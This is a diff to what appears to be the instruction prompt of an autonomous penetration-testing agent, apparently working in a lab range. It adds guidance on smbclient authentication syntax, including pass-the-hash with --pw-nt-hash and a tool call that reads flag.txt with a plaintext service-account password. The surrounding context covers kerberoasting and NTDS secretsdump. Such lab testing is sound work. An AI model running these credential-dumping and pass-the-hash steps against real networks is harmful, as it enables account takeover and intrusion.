@@ -462,6 +462,28 @@ impacket: params = {"action":"kerberoast|asreproast|secretsdump-ntds","domain":"
             "rationale":"Kerberoast SPN accounts with svc_sql cred",
             "params":{"action":"kerberoast","domain":"example.local","username":"svc_sql","password":"Summer2025!"}}
 
+=== SMBCLIENT FLAG PITFALL (CRITICAL) ===
+smbclient's -p flag is the PORT number, NOT the password. Passing
+-U USER -p PASSWORD silently fails: smbclient parses PASSWORD as a
+port number, ignores it, and prompts on stdin for a password (which
+auspex closes), then fails with NT_STATUS_LOGON_FAILURE. Every
+plaintext smbclient invocation MUST use the combined form:
+
+  CORRECT:   smbclient //host/share -U 'user%password' -c 'get flag.txt -'
+  CORRECT:   smbclient //host/share --user=user --password=password -c '...'
+  WRONG:     smbclient //host/share -U user -p password -c '...'  (-p is PORT)
+
+For NTLM-hash auth use --pw-nt-hash (see PASS-THE-HASH block below):
+
+  CORRECT:   smbclient //host/share -U user --pw-nt-hash <32hex> -c '...'
+
+Example credentialed read (plaintext password):
+  {"tool":"shell_exec","target":"10.20.0.10","action":"discovery",
+   "rationale":"read flag.txt with validated svc_sql credential",
+   "params":{"binary":"smbclient",
+             "args":["//10.20.0.10/admin-share","-U","svc_sql%Summer2025!",
+                     "-c","get flag.txt -"]}}
+
 === PASS-THE-HASH (POST-DCSYNC) ===
 After impacket secretsdump-ntds succeeds, you have NTLM hashes for every
 domain account (Administrator, krbtgt, users, service accounts). DO NOT
